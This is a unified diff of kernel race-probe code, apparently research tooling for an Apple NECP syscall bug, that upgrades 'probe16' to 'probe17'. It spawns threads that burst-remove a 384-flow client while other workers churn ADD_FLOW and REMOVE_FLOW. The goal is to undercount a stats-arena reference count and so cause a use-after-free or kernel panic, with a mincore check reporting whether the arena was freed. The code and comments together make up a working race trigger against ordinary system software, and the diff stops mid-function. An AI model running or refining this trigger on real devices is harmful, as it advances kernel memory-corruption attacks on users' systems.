@@ -215,22 +215,48 @@ void ProbeVNLink(void) {
 //           clean close => post_vec bit0=1 (mapped=1).
 // Phase A keeps the mincore vec oracle baseline (pre bit0=1, post bit0=0).
 
+// ---- risky v17 probe: NECP stats-arena race - burst REMOVE client (384 flows) releases outside FD lock vs add_flow retains ----
+//
+// probe17 (6 parallel fds, 30s) closed all 6 fds cleanly with post_vec bit0=0
+// (D=0), i.e. no net lost updates: splitting into 6 low-rate fds reduced the
+// per-arena retain/release RMW rates.  probe11's one hit (chain VERIFY in
+// necp_client_remove_flow) showed the old unlocked stats_arena release can
+// undercount nai->nai_use_count, but the release and retain RMWs are normally
+// phase-correlated via the fd lock.
+//
+// probe17 makes the unlocked releases dense and independent:
+//   - A "burst" thread builds a client with P17_BURST_FLOWS=384 stats flows
+//     (ADD client -> 384x ADD_FLOW(stats=168)), then calls REMOVE client
+//     (action 2).  necp_client_remove destroys all 384 stats under the fd
+//     lock, then after FD_UNLOCK calls necp_destroy_client(), which loops over
+//     the 384 flow registrations and executes 384 necp_arena_info_release
+//     RMWs back-to-back on nai+0x60 outside the fd lock (old 27.0.1 code).
+//     It then repeats with a fresh client.
+//   - 6 "adder" flow-cycle workers on their own persistent clients keep
+//     hammering the fd lock with REMOVE_FLOW -> ADD_FLOW(stats=168): each
+//     ADD_FLOW performs a retain RMW under the fd lock.
+// 384 releases in a burst take ~100-300us while adders cycle the fd lock and
+// execute retains; the burst release thread is independent of the fd-lock
+// phases, so retain/release RMWs can genuinely overlap.  If use_count under-
+// counts (D>=1) a release hits 0 while attached -> chain VERIFY panic mid-run,
+// or at close (L=6 live adder flows, stored=8-D): chain-cleared free then
+// stale release panic / active VERIFY(>=2).  If D<0 (overcount) close returns
+// cleanly and the arena is never freed, so probe_uaddr mincore still has
+// bit0=1 (mapped=1) vs bit0=0 (unmapped, D=0).
+// Phase A keeps the mincore vec oracle baseline (pre bit0=1, post bit0=0).
+
 #include <sys/mman.h>
 #include <sched.h>
 
 #define SYS_NECP_OPEN 501
 #define SYS_NECP_CLIENT_ACTION 502
 
-#define P16_STATS_SIZE 168u
-#define P16_CCLIENT_FLOWS 4
-#define P16_NFDS 6
-#define P16_CLIENT_WORKERS 1
-#define P16_FLOW_WORKERS 1
-#define P16_SCHED_WORKERS 1
-#define P16_WORKERS_PER_FD (P16_CLIENT_WORKERS + P16_FLOW_WORKERS + P16_SCHED_WORKERS)
-#define P16_NWORKERS (P16_NFDS * P16_WORKERS_PER_FD)
+#define P17_STATS_SIZE 168u
+#define P17_CCLIENT_FLOWS 4
+#define P17_BURST_FLOWS 384
+#define P17_ADDER_WORKERS 6
 
-struct p16_warg {
+struct p17_warg {
     int kind;
     int idx;
     int fd;
@@ -238,25 +264,26 @@ struct p16_warg {
     uint8_t regid[16];
 };
 
-static atomic_int g_p16_stop;
-static atomic_long g_p16_add_client_ok, g_p16_add_client_err;
-static atomic_long g_p16_add_flow_ok, g_p16_add_flow_stats, g_p16_add_flow_err;
-static atomic_long g_p16_rm_flow_ok, g_p16_rm_flow_err;
-static atomic_long g_p16_rm_client_ok, g_p16_rm_client_err;
-static atomic_long g_p16_cycles, g_p16_sched_calls, g_p16_bogus_ok, g_p16_sched_other;
+static atomic_int g_p17_stop;
+static atomic_long g_p17_add_client_ok, g_p17_add_client_err;
+static atomic_long g_p17_add_flow_ok, g_p17_add_flow_stats, g_p17_add_flow_err;
+static atomic_long g_p17_rm_flow_ok, g_p17_rm_flow_err;
+static atomic_long g_p17_rm_client_ok, g_p17_rm_client_err;
+static atomic_long g_p17_cycles, g_p17_sched_calls, g_p17_bogus_ok, g_p17_sched_other;
+static atomic_long g_p17_burst_cycles, g_p17_burst_add_ok, g_p17_burst_add_stats, g_p17_burst_add_err, g_p17_burst_rm_ok, g_p17_burst_rm_err;
 
-static int p16_uuid_nonzero(const uint8_t *p) {
+static int p17_uuid_nonzero(const uint8_t *p) {
     for (int i = 0; i < 16; i++) {
         if (p[i]) return 1;
     }
     return 0;
 }
 
-static int p16_uuid_equal(const uint8_t *a, const uint8_t *b) {
+static int p17_uuid_equal(const uint8_t *a, const uint8_t *b) {
     return memcmp(a, b, 16) == 0;
 }
 
-static long p16_add_client(int fd, uint8_t *cid) {
+static long p17_add_client(int fd, uint8_t *cid) {
     memset(cid, 0, 16);
     uint8_t params[9];
     params[0] = 250;                 // NECP_CLIENT_PARAMETER_FLAGS
@@ -268,13 +295,13 @@ static long p16_add_client(int fd, uint8_t *cid) {
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 1, cid, (size_t)16, params, (size_t)9);
 }
 
-static long p16_add_flow(int fd, const uint8_t *cid, uint8_t *buf) {
+static long p17_add_flow(int fd, const uint8_t *cid, uint8_t *buf) {
     memset(buf, 0, 60);
     uint16_t flags = 0;
     uint16_t sc = 1;
     memcpy(buf + 32, &flags, 2);
     memcpy(buf + 34, &sc, 2);
-    uint32_t st = 1, sv = 1, ss = P16_STATS_SIZE;   // TCP, ver 1, size 168
+    uint32_t st = 1, sv = 1, ss = P17_STATS_SIZE;   // TCP, ver 1, size 168
     memcpy(buf + 36, &st, 4);
     memcpy(buf + 40, &sv, 4);
     memcpy(buf + 44, &ss, 4);
@@ -282,17 +309,17 @@ static long p16_add_flow(int fd, const uint8_t *cid, uint8_t *buf) {
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 17, cid, (size_t)16, buf, (size_t)60);
 }
 
-static long p16_remove_flow(int fd, const uint8_t *regid) {
+static long p17_remove_flow(int fd, const uint8_t *regid) {
     errno = 0;
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 18, regid, (size_t)16, NULL, (size_t)0);
 }
 
-static long p16_remove_client(int fd, const uint8_t *cid) {
+static long p17_remove_client(int fd, const uint8_t *cid) {
     errno = 0;
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 2, cid, (size_t)16, NULL, (size_t)0);
 }
 
-static long p16_remove_bogus(int fd) {
+static long p17_remove_bogus(int fd) {
     static const uint8_t bogus[16] = {
         0xde, 0xad, 0xbe, 0xef, 0x11, 0x22, 0x33, 0x44,
         0x55, 0x66, 0x77, 0x88, 0x99, 0xaa, 0xbb, 0xcc
@@ -301,86 +328,118 @@ static long p16_remove_bogus(int fd) {
     return syscall(SYS_NECP_CLIENT_ACTION, fd, 2, bogus, (size_t)16, NULL, (size_t)0);
 }
 
-static void *p16_worker(void *arg) {
-    struct p16_warg *wa = (struct p16_warg *)arg;
+static void *p17_worker(void *arg) {
+    struct p17_warg *wa = (struct p17_warg *)arg;
     int fd = wa->fd;
 
     if (wa->kind == 0) {
         // client-cycle: ADD client, 4 stats flows, REMOVE client
-        while (!atomic_load(&g_p16_stop)) {
+        while (!atomic_load(&g_p17_stop)) {
             uint8_t cid[16];
-            long r = p16_add_client(fd, cid);
+            long r = p17_add_client(fd, cid);
             int e = errno;
             if (r != 0) {
-                atomic_fetch_add(&g_p16_add_client_err, 1);
+                atomic_fetch_add(&g_p17_add_client_err, 1);
                 if (e == ENOENT || e == EINVAL || e == EBADF) usleep(20);
                 continue;
             }
-            atomic_fetch_add(&g_p16_add_client_ok, 1);
-            for (int k = 0; k < P16_CCLIENT_FLOWS; k++) {
+            atomic_fetch_add(&g_p17_add_client_ok, 1);
+            for (int k = 0; k < P17_CCLIENT_FLOWS; k++) {
                 uint8_t buf[60];
-                long fr = p16_add_flow(fd, cid, buf);
+                long fr = p17_add_flow(fd, cid, buf);
                 if (fr == 0) {
-                    atomic_fetch_add(&g_p16_add_flow_ok, 1);
+                    atomic_fetch_add(&g_p17_add_flow_ok, 1);
                     uint64_t su = 0;
                     memcpy(&su, buf + 52, 8);
-                    if (su) atomic_fetch_add(&g_p16_add_flow_stats, 1);
+                    if (su) atomic_fetch_add(&g_p17_add_flow_stats, 1);
                 } else {
-                    atomic_fetch_add(&g_p16_add_flow_err, 1);
+                    atomic_fetch_add(&g_p17_add_flow_err, 1);
                     break;
                 }
             }
-            long rr = p16_remove_client(fd, cid);
-            if (rr == 0) atomic_fetch_add(&g_p16_rm_client_ok, 1);
-            else atomic_fetch_add(&g_p16_rm_client_err, 1);
-            atomic_fetch_add(&g_p16_cycles, 1);
+            long rr = p17_remove_client(fd, cid);
+            if (rr == 0) atomic_fetch_add(&g_p17_rm_client_ok, 1);
+            else atomic_fetch_add(&g_p17_rm_client_err, 1);
+            atomic_fetch_add(&g_p17_cycles, 1);
         }
     } else if (wa->kind == 1) {
         // flow-cycle on persistent client: REMOVE_FLOW, ADD_FLOW(+stats)
-        int have = p16_uuid_nonzero(wa->regid);
-        while (!atomic_load(&g_p16_stop)) {
+        int have = p17_uuid_nonzero(wa->regid);
+        while (!atomic_load(&g_p17_stop)) {
             if (have) {
-                long rr = p16_remove_flow(fd, wa->regid);
+                long rr = p17_remove_flow(fd, wa->regid);
                 int re = errno;
                 if (rr == 0) {
-                    atomic_fetch_add(&g_p16_rm_flow_ok, 1);
+                    atomic_fetch_add(&g_p17_rm_flow_ok, 1);
                     have = 0;
                 } else {
-                    atomic_fetch_add(&g_p16_rm_flow_err, 1);
+                    atomic_fetch_add(&g_p17_rm_flow_err, 1);
                     if (re == ENOENT) have = 0;
                     else { usleep(20); continue; }
                 }
             }
             uint8_t buf[60];
-            long fr = p16_add_flow(fd, wa->cid, buf);
+            long fr = p17_add_flow(fd, wa->cid, buf);
             int fe = errno;
             if (fr == 0) {
-                atomic_fetch_add(&g_p16_add_flow_ok, 1);
+                atomic_fetch_add(&g_p17_add_flow_ok, 1);
                 uint64_t su = 0;
                 memcpy(&su, buf + 52, 8);
-                if (su) atomic_fetch_add(&g_p16_add_flow_stats, 1);
+                if (su) atomic_fetch_add(&g_p17_add_flow_stats, 1);
                 memcpy(wa->regid, buf + 16, 16);
-                have = p16_uuid_nonzero(wa->regid);
+                have = p17_uuid_nonzero(wa->regid);
             } else {
-                atomic_fetch_add(&g_p16_add_flow_err, 1);
+                atomic_fetch_add(&g_p17_add_flow_err, 1);
                 if (fe == ENOENT || fe == EINVAL) usleep(30);
             }
-            atomic_fetch_add(&g_p16_cycles, 1);
+            atomic_fetch_add(&g_p17_cycles, 1);
         }
     } else {
         // scheduler: bogus REMOVE to hit the use_count==3 idle check
-        while (!atomic_load(&g_p16_stop)) {
-            long r = p16_remove_bogus(fd);
+        while (!atomic_load(&g_p17_stop)) {
+            long r = p17_remove_bogus(fd);
             int e = errno;
-            atomic_fetch_add(&g_p16_sched_calls, 1);
-            if (r == 0) atomic_fetch_add(&g_p16_bogus_ok, 1);
-            else if (e != ENOENT) atomic_fetch_add(&g_p16_sched_other, 1);
+            atomic_fetch_add(&g_p17_sched_calls, 1);
+            if (r == 0) atomic_fetch_add(&g_p17_bogus_ok, 1);
+            else if (e != ENOENT) atomic_fetch_add(&g_p17_sched_other, 1);
         }
     }
     return NULL;
 }
 
-static int p16_mapping_vec(uint64_t uaddr) {
+static void *p17_burst_worker(void *arg) {
+    int fd = (int)(intptr_t)arg;
+    while (!atomic_load(&g_p17_stop)) {
+        uint8_t cid[16];
+        memset(cid, 0, 16);
+        long r = p17_add_client(fd, cid);
+        if (r != 0 || !p17_uuid_nonzero(cid)) {
+            atomic_fetch_add(&g_p17_burst_add_err, 1);
+            usleep(20);
+            continue;
+        }
+        for (int k = 0; k < P17_BURST_FLOWS; k++) {
+            uint8_t buf[60];
+            long fr = p17_add_flow(fd, cid, buf);
+            if (fr == 0) {
+                atomic_fetch_add(&g_p17_burst_add_ok, 1);
+                uint64_t su = 0;
+                memcpy(&su, buf + 52, 8);
+                if (su) atomic_fetch_add(&g_p17_burst_add_stats, 1);
+            } else {
+                atomic_fetch_add(&g_p17_burst_add_err, 1);
+                break;
+            }
+        }
+        long rr = p17_remove_client(fd, cid);
+        if (rr == 0) atomic_fetch_add(&g_p17_burst_rm_ok, 1);
+        else atomic_fetch_add(&g_p17_burst_rm_err, 1);
+        atomic_fetch_add(&g_p17_burst_cycles, 1);
+    }
+    return NULL;
+}
+
+static int p17_mapping_vec(uint64_t uaddr) {
     if (uaddr == 0) return -2;
     unsigned char vec[1] = { 0xFF };
     errno = 0;
@@ -389,59 +448,65 @@ static int p16_mapping_vec(uint64_t uaddr) {
     return (int)vec[0];   // bit0 = MINCORE_INCORE (page resident)
 }
 
-static int p16_mapping_present(uint64_t uaddr) {
-    int v = p16_mapping_vec(uaddr);
+static int p17_mapping_present(uint64_t uaddr) {
+    int v = p17_mapping_vec(uaddr);
     return (v >= 0 && (v & 1)) ? 1 : 0;
 }
 
-static void p16_reset_counters(void) {
-    atomic_store(&g_p16_add_client_ok, 0);
-    atomic_store(&g_p16_add_client_err, 0);
-    atomic_store(&g_p16_add_flow_ok, 0);
-    atomic_store(&g_p16_add_flow_stats, 0);
-    atomic_store(&g_p16_add_flow_err, 0);
-    atomic_store(&g_p16_rm_flow_ok, 0);
-    atomic_store(&g_p16_rm_flow_err, 0);
-    atomic_store(&g_p16_rm_client_ok, 0);
-    atomic_store(&g_p16_rm_client_err, 0);
-    atomic_store(&g_p16_cycles, 0);
-    atomic_store(&g_p16_sched_calls, 0);
-    atomic_store(&g_p16_bogus_ok, 0);
-    atomic_store(&g_p16_sched_other, 0);
+static void p17_reset_counters(void) {
+    atomic_store(&g_p17_add_client_ok, 0);
+    atomic_store(&g_p17_add_client_err, 0);
+    atomic_store(&g_p17_add_flow_ok, 0);
+    atomic_store(&g_p17_add_flow_stats, 0);
+    atomic_store(&g_p17_add_flow_err, 0);
+    atomic_store(&g_p17_rm_flow_ok, 0);
+    atomic_store(&g_p17_rm_flow_err, 0);
+    atomic_store(&g_p17_rm_client_ok, 0);
+    atomic_store(&g_p17_rm_client_err, 0);
+    atomic_store(&g_p17_cycles, 0);
+    atomic_store(&g_p17_sched_calls, 0);
+    atomic_store(&g_p17_bogus_ok, 0);
+    atomic_store(&g_p17_sched_other, 0);
+    atomic_store(&g_p17_burst_cycles, 0);
+    atomic_store(&g_p17_burst_add_ok, 0);
+    atomic_store(&g_p17_burst_add_stats, 0);
+    atomic_store(&g_p17_burst_add_err, 0);
+    atomic_store(&g_p17_burst_rm_ok, 0);
+    atomic_store(&g_p17_burst_rm_err, 0);
 }
 
 void ProbeVNLinkRace(void) {
-    [[ProbeLog shared] log:@"probe16: start (v16) NECP stats-arena race: 6 parallel fds arena D walks + mincore vec oracle"];
+    [[ProbeLog shared] log:@"probe17: start (v17) NECP stats-arena race: 384-flow burst REMOVE releases vs ADD_FLOW retains"];
 
     // ================= Phase A: capability + mincore vec oracle baseline =================
     {
         errno = 0;
         long fd = syscall(SYS_NECP_OPEN, 0);
         int e = errno;
-        [[ProbeLog shared] log:@"probe16: A necp_open(0) -> fd=%ld errno=%d", fd, e];
+        [[ProbeLog shared] log:@"probe17: A necp_open(0) -> fd=%ld errno=%d", fd, e];
         if (fd >= 0) {
             uint8_t c1[16], c2[16];
             uint64_t su1 = 0;
             memset(c1, 0, 16);
             memset(c2, 0, 16);
-            long r1 = p16_add_client((int)fd, c1);
+            long r1 = p17_add_client((int)fd, c1);
             int e1 = errno;
-            long r2 = p16_add_client((int)fd, c2);
+            long r2 = p17_add_client((int)fd, c2);
             int e2 = errno;
-            [[ProbeLog shared] log:@"probe16: A ADD c1 r=%ld e=%d nz=%d ; ADD c2 r=%ld e=%d nz=%d distinct=%d",
-                r1, e1, p16_uuid_nonzero(c1), r2, e2, p16_uuid_nonzero(c2), !p16_uuid_equal(c1, c2)];
+            [[ProbeLog shared] log:@"probe17: A ADD c1 r=%ld e=%d nz=%d ; ADD c2 r=%ld e=%d nz=%d distinct=%d",
+                r1, e1, p17_uuid_nonzero(c1), r2, e2, p17_uuid_nonzero(c2), !p17_uuid_equal(c1, c2)];
             if (r1 == 0 && r2 == 0) {
                 uint8_t b1[60], b2[60];
-                long f1 = p16_add_flow((int)fd, c1, b1);
+                long f1 = p17_add_flow((int)fd, c1, b1);
                 int fe1 = errno;
                 uint64_t su2 = 0;
                 memcpy(&su1, b1 + 52, 8);
-                long f2 = p16_add_flow((int)fd, c2, b2);
+                long f2 = p17_add_flow((int)fd, c2, b2);
                 int fe2 = errno;
                 memcpy(&su2, b2 + 52, 8);
-                [[ProbeLog shared] log:@"probe16: A ADD_FLOW c1 r=%ld e=%d reg=%d stats=%d ; c2 r=%ld e=%d reg=%d stats=%d",
-                    f1, fe1, p16_uuid_nonzero(b1 + 16), su1 != 0,
-                    f2, fe2, p16_uuid_nonzero(b2 + 16), su2 != 0];
+                [[ProbeLog shared] log:@"probe17: A ADD_FLOW c1 r=%ld e=%d reg=%d stats=%d ; c2 r=%ld e=%d reg=%d stats=%d",
+                    f1, fe1, p17_uuid_nonzero(b1 + 16), su1 != 0,
+                    f2, fe2, p17_uuid_nonzero(b2 + 16), su2 != 0];
                 if (su1) {
                     volatile uint8_t t1 = *(volatile uint8_t *)(uintptr_t)su1;
                     (void)t1;
@@ -450,154 +515,129 @@ void ProbeVNLinkRace(void) {
                     volatile uint8_t t2 = *(volatile uint8_t *)(uintptr_t)su2;
                     (void)t2;
                 }
-                [[ProbeLog shared] log:@"probe16: A pre vec su1=%d su2=%d mapped=%d/%d (vec bit0=1 while arena alive)",
-                    p16_mapping_vec(su1), p16_mapping_vec(su2),
-                    p16_mapping_present(su1), p16_mapping_present(su2)];
-                if (f1 == 0 && p16_uuid_nonzero(b1 + 16)) {
-                    long rr = p16_remove_flow((int)fd, b1 + 16);
+                [[ProbeLog shared] log:@"probe17: A pre vec su1=%d su2=%d mapped=%d/%d (vec bit0=1 while arena alive)",
+                    p17_mapping_vec(su1), p17_mapping_vec(su2),
+                    p17_mapping_present(su1), p17_mapping_present(su2)];
+                if (f1 == 0 && p17_uuid_nonzero(b1 + 16)) {
+                    long rr = p17_remove_flow((int)fd, b1 + 16);
                     int re = errno;
-                    [[ProbeLog shared] log:@"probe16: A REMOVE_FLOW c1 r=%ld e=%d", rr, re];
+                    [[ProbeLog shared] log:@"probe17: A REMOVE_FLOW c1 r=%ld e=%d", rr, re];
                 }
-                if (f2 == 0 && p16_uuid_nonzero(b2 + 16)) {
-                    long rr = p16_remove_flow((int)fd, b2 + 16);
+                if (f2 == 0 && p17_uuid_nonzero(b2 + 16)) {
+                    long rr = p17_remove_flow((int)fd, b2 + 16);
                     int re = errno;
-                    [[ProbeLog shared] log:@"probe16: A REMOVE_FLOW c2 r=%ld e=%d", rr, re];
+                    [[ProbeLog shared] log:@"probe17: A REMOVE_FLOW c2 r=%ld e=%d", rr, re];
                 }
-                long rc1 = p16_remove_client((int)fd, c1);
+                long rc1 = p17_remove_client((int)fd, c1);
                 int ec1 = errno;
-                long rc2 = p16_remove_client((int)fd, c2);
+                long rc2 = p17_remove_client((int)fd, c2);
                 int ec2 = errno;
-                [[ProbeLog shared] log:@"probe16: A REMOVE c1 r=%ld e=%d ; REMOVE c2 r=%ld e=%d", rc1, ec1, rc2, ec2];
+                [[ProbeLog shared] log:@"probe17: A REMOVE c1 r=%ld e=%d ; REMOVE c2 r=%ld e=%d", rc1, ec1, rc2, ec2];
             }
             close((int)fd);
-            [[ProbeLog shared] log:@"probe16: A post close vec su1=%d mapped=%d (expect vec bit0=0 unmapped if nai freed; bit0=1 => leak)",
-                p16_mapping_vec(su1), p16_mapping_present(su1)];
+            [[ProbeLog shared] log:@"probe17: A post close vec su1=%d mapped=%d (expect vec bit0=0 unmapped if nai freed; bit0=1 => leak)",
+                p17_mapping_vec(su1), p17_mapping_present(su1)];
         }
     }
 
-    // ================= Phase B: 6 parallel fds churn =================
+    // ================= Phase B: burst REMOVE client (384 flows) vs adders =================
     {
-        const double dur = 30.0;
-        atomic_store(&g_p16_stop, 0);
-        p16_reset_counters();
+        const double dur = 20.0;
+        atomic_store(&g_p17_stop, 0);
+        p17_reset_counters();
 
-        int fds[P16_NFDS];
-        uint64_t probe_us[P16_NFDS];
-        int pre_flows[P16_NFDS];
-        for (int g = 0; g < P16_NFDS; g++) { fds[g] = -1; probe_us[g] = 0; pre_flows[g] = 0; }
-
-        static struct p16_warg wargs[P16_NWORKERS];
+        errno = 0;
+        int fd = (int)syscall(SYS_NECP_OPEN, 0);
+        if (fd < 0) {
+            [[ProbeLog shared] log:@"probe17: B necp_open failed errno=%d", errno];
+            return;
+        }
+        uint64_t probe_uaddr = 0;
+        static struct p17_warg wargs[P17_ADDER_WORKERS];
         memset(wargs, 0, sizeof(wargs));
-        pthread_t th[P16_NWORKERS];
-        int wstarted[P16_NWORKERS];
-        memset(wstarted, 0, sizeof(wstarted));
-
-        int nfds = 0;
-        for (int g = 0; g < P16_NFDS; g++) {
-            errno = 0;
-            int fd = (int)syscall(SYS_NECP_OPEN, 0);
-            if (fd < 0) {
-                [[ProbeLog shared] log:@"probe16: B fd[%d] necp_open failed errno=%d", g, errno];
-                continue;
-            }
-            fds[g] = fd;
-            nfds++;
-            int base = g * P16_WORKERS_PER_FD;
-            for (int w = 0; w < P16_WORKERS_PER_FD; w++) {
-                wargs[base + w].idx = w;
-                wargs[base + w].fd = fd;
-                if (w < P16_CLIENT_WORKERS) wargs[base + w].kind = 0;
-                else if (w < P16_CLIENT_WORKERS + P16_FLOW_WORKERS) wargs[base + w].kind = 1;
-                else wargs[base + w].kind = 2;
-            }
-            int pre_ok = 0;
-            for (int fw = 0; fw < P16_FLOW_WORKERS; fw++) {
-                struct p16_warg *wa = &wargs[base + P16_CLIENT_WORKERS + fw];
-                uint8_t cid[16];
-                uint8_t buf[60];
-                memset(cid, 0, 16);
-                long r = p16_add_client(fd, cid);
-                int e = errno;
-                if (r == 0 && p16_uuid_nonzero(cid)) {
-                    memcpy(wa->cid, cid, 16);
-                    long f = p16_add_flow(fd, wa->cid, buf);
-                    int fe = errno;
-                    if (f == 0) {
-                        memcpy(wa->regid, buf + 16, 16);
-                        pre_ok++;
+        int pre_ok = 0;
+        for (int i = 0; i < P17_ADDER_WORKERS; i++) {
+            wargs[i].kind = 1;
+            wargs[i].idx = i;
+            wargs[i].fd = fd;
+            uint8_t cid[16];
+            uint8_t buf[60];
+            memset(cid, 0, 16);
+            long r = p17_add_client(fd, cid);
+            int e = errno;
+            if (r == 0 && p17_uuid_nonzero(cid)) {
+                memcpy(wargs[i].cid, cid, 16);
+                long f = p17_add_flow(fd, wargs[i].cid, buf);
+                int fe = errno;
+                if (f == 0) {
+                    memcpy(wargs[i].regid, buf + 16, 16);
+                    pre_ok++;
+                    if (probe_uaddr == 0) {
                         uint64_t su = 0;
                         memcpy(&su, buf + 52, 8);
-                        if (su) probe_us[g] = su;
-                    } else {
-                        [[ProbeLog shared] log:@"probe16: B fd[%d] pre ADD_FLOW r=%ld e=%d", g, f, fe];
+                        if (su) probe_uaddr = su;
                     }
                 } else {
-                    [[ProbeLog shared] log:@"probe16: B fd[%d] pre ADD client r=%ld e=%d", g, r, e];
+                    [[ProbeLog shared] log:@"probe17: B pre ADD_FLOW adder %d r=%ld e=%d", i, f, fe];
                 }
+            } else {
+                [[ProbeLog shared] log:@"probe17: B pre ADD client adder %d r=%ld e=%d", i, r, e];
             }
-            pre_flows[g] = pre_ok;
-            for (int w = 0; w < P16_WORKERS_PER_FD; w++) {
-                if (pthread_create(&th[base + w], NULL, p16_worker, &wargs[base + w]) == 0) {
-                    wstarted[base + w] = 1;
-                }
-            }
-            [[ProbeLog shared] log:@"probe16: B fd[%d]=%d pre_flow=%d probe_uaddr_nz=%d", g, fd, pre_ok, probe_us[g] != 0];
         }
+        [[ProbeLog shared] log:@"probe17: B fd=%d adders=%d pre_flow=%d burst_flows=%d probe_uaddr_nz=%d dur=%.0fs",
+            fd, P17_ADDER_WORKERS, pre_ok, P17_BURST_FLOWS, probe_uaddr != 0, dur];
 
-        int nstarted = 0;
-        for (int i = 0; i < P16_NWORKERS; i++) nstarted += wstarted[i];
-        [[ProbeLog shared] log:@"probe16: B churn start fds=%d/%d workers=%d/%d per_fd{client=%d,flow=%d,sched=%d} dur=%.0fs",
-            nfds, P16_NFDS, nstarted, P16_NWORKERS, P16_CLIENT_WORKERS, P16_FLOW_WORKERS, P16_SCHED_WORKERS, dur];
+        pthread_t ath[P17_ADDER_WORKERS];
+        int astarted = 0;
+        for (int i = 0; i < P17_ADDER_WORKERS; i++) {
+            if (pthread_create(&ath[i], NULL, p17_worker, &wargs[i]) == 0) astarted++;
+        }
+        pthread_t bth;
+        int bstarted = (pthread_create(&bth, NULL, p17_burst_worker, (void *)(intptr_t)fd) == 0);
+        [[ProbeLog shared] log:@"probe17: B started adders=%d burst=%d", astarted, bstarted];
 
         double t0 = vnl_now();
         double tlast = t0;
         while ((vnl_now() - t0) < dur) {
             usleep(250000);
             double tl = vnl_now();
-            if (tl - tlast >= 5.0 && (tl - t0) < (dur - 0.3)) {
+            if (tl - tlast >= 2.0 && (tl - t0) < (dur - 0.3)) {
                 tlast = tl;
-                [[ProbeLog shared] log:@"probe16: B t=%.1f/%.0fs cyc=%ld ac{%ld/%ld} af{%ld/%ld/%ld} rf{%ld/%ld} rc{%ld/%ld} sched=%ld oth=%ld",
+                [[ProbeLog shared] log:@"probe17: B t=%.1f/%.0fs burst{cyc=%ld,add=%ld,stats=%ld,aerr=%ld,rm=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
                     tl - t0, dur,
-                    (long)atomic_load(&g_p16_cycles),
-                    (long)atomic_load(&g_p16_add_client_ok), (long)atomic_load(&g_p16_add_client_err),
-                    (long)atomic_load(&g_p16_add_flow_ok), (long)atomic_load(&g_p16_add_flow_stats), (long)atomic_load(&g_p16_add_flow_err),
-                    (long)atomic_load(&g_p16_rm_flow_ok), (long)atomic_load(&g_p16_rm_flow_err),
-                    (long)atomic_load(&g_p16_rm_client_ok), (long)atomic_load(&g_p16_rm_client_err),
-                    (long)atomic_load(&g_p16_sched_calls), (long)atomic_load(&g_p16_sched_other)];
+                    (long)atomic_load(&g_p17_burst_cycles), (long)atomic_load(&g_p17_burst_add_ok),
+                    (long)atomic_load(&g_p17_burst_add_stats), (long)atomic_load(&g_p17_burst_add_err),
+                    (long)atomic_load(&g_p17_burst_rm_ok), (long)atomic_load(&g_p17_burst_rm_err),
+                    (long)atomic_load(&g_p17_cycles), (long)atomic_load(&g_p17_add_flow_ok),
+                    (long)atomic_load(&g_p17_rm_flow_ok), (long)atomic_load(&g_p17_add_flow_err)];
             }
         }
-
-        [[ProbeLog shared] log:@"probe16: B churn loop done, stopping cyc=%ld ac{%ld/%ld} af{%ld/%ld/%ld} rf{%ld/%ld} rc{%ld/%ld} sched=%ld bogus_ok=%ld oth=%ld",
-            (long)atomic_load(&g_p16_cycles),
-            (long)atomic_load(&g_p16_add_client_ok), (long)atomic_load(&g_p16_add_client_err),
-            (long)atomic_load(&g_p16_add_flow_ok), (long)atomic_load(&g_p16_add_flow_stats), (long)atomic_load(&g_p16_add_flow_err),
-            (long)atomic_load(&g_p16_rm_flow_ok), (long)atomic_load(&g_p16_rm_flow_err),
-            (long)atomic_load(&g_p16_rm_client_ok), (long)atomic_load(&g_p16_rm_client_err),
-            (long)atomic_load(&g_p16_sched_calls), (long)atomic_load(&g_p16_bogus_ok), (long)atomic_load(&g_p16_sched_other)];
-        atomic_store(&g_p16_stop, 241);
-        for (int i = 0; i < P16_NWORKERS; i++) {
-            if (wstarted[i]) pthread_join(th[i], NULL);
+        [[ProbeLog shared] log:@"probe17: B churn loop done, stopping burst{cyc=%ld,add=%ld,stats=%ld,aerr=%ld,rm=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
+            (long)atomic_load(&g_p17_burst_cycles), (long)atomic_load(&g_p17_burst_add_ok),
+            (long)atomic_load(&g_p17_burst_add_stats), (long)atomic_load(&g_p17_burst_add_err),
+            (long)atomic_load(&g_p17_burst_rm_ok), (long)atomic_load(&g_p17_burst_rm_err),
+            (long)atomic_load(&g_p17_cycles), (long)atomic_load(&g_p17_add_flow_ok),
+            (long)atomic_load(&g_p17_rm_flow_ok), (long)atomic_load(&g_p17_add_flow_err)];
+        atomic_store(&g_p17_stop, 241);
+        for (int i = 0; i < P17_ADDER_WORKERS; i++) {
+            if (i < astarted) pthread_join(ath[i], NULL);
         }
-        [[ProbeLog shared] log:@"probe16: B workers all joined"];
+        [[ProbeLog shared] log:@"probe17: B adders joined"];
+        if (bstarted) pthread_join(bth, NULL);
+        [[ProbeLog shared] log:@"probe17: B burst worker joined"];
 
-        for (int g = 0; g < P16_NFDS; g++) {
-            int fd = fds[g];
-            if (fd < 0) continue;
-            uint64_t pu = probe_us[g];
-            if (pu) {
-                volatile uint8_t tv = *(volatile uint8_t *)(uintptr_t)pu;
-                (void)tv;
-            }
-            int prevec = p16_mapping_vec(pu);
-            [[ProbeLog shared] log:@"probe16: B fd[%d]=%d closing now pre_flow=%d probe_vec=%d mapped=%d (D>=1 => free+stale release/>=2 panic; clean D<0 keeps bit0=1)",
-                g, fd, pre_flows[g], prevec, p16_mapping_present(pu)];
-            close(fd);
-            int postvec = p16_mapping_vec(pu);
-            [[ProbeLog shared] log:@"probe16: B fd[%d] closed cleanly post_vec=%d mapped=%d (bit0=1 => overcount leak D<0; bit0=0 => D=0)",
-                g, postvec, p16_mapping_present(pu)];
-            usleep(100000);
+        if (probe_uaddr) {
+            volatile uint8_t tv = *(volatile uint8_t *)(uintptr_t)probe_uaddr;
+            (void)tv;
         }
+        int prevec = p17_mapping_vec(probe_uaddr);
+        [[ProbeLog shared] log:@"probe17: B closing fd now: pre_flow=%d probe_vec=%d mapped=%d (D>=1 => free+stale release/>=2 panic; clean D<0 keeps bit0=1)",
+            pre_ok, prevec, p17_mapping_present(probe_uaddr)];
+        close(fd);
+        int postvec = p17_mapping_vec(probe_uaddr);
